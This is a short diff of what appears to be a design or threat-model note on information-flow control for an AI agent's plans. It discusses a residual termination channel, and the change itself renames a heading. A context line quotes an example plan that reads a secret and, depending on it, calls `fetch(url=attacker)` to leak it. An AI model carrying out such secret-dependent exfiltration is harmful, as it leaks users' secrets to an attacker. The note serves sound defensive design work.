@@ -18,6 +18,6 @@ A plan such as `r = read_secret; if r.flag: call flaky; fetch(url=attacker)` lea
 
 The residual channel is termination: whether calls after the faulting node are made still depends on the data behind `pc`, at most one bit per run. It is stated in the threat model. Tasks whose plans fault inside an untrusted branch now fail instead of being retried with a new plan.
 
-## Overrides the build prompt?
+## Differs from the original specification?
 
 No.
